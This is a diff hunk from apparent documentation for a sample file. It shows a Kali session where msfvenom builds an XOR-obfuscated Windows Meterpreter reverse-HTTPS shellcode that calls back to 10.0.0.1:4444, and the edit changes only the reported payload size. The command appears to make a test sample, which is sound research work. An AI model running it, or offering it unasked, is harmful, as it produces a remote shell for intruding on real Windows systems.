@@ -7,9 +7,9 @@ The first sample file is an obfuscated Windows shellcode file (obfuscated-window
 root@kali:~# msfvenom -a x86 --platform windows -p windows/meterpreter/reverse_https -e x86/xor_dynamic --format raw -o obfuscated-windows-shellcode.bin LHOST=10.0.0.1 LPORT=4444
 Found 1 compatible encoders
 Attempting to encode payload with 1 iterations of x86/xor_dynamic
-x86/xor_dynamic succeeded with size 527 (iteration=0)
-x86/xor_dynamic chosen with final size 527
-Payload size: 527 bytes
+x86/xor_dynamic succeeded with size 647 (iteration=0)
+x86/xor_dynamic chosen with final size 647
+Payload size: 647 bytes
 Saved as: obfuscated-windows-shellcode.bin
 root@kali:~#
 ```
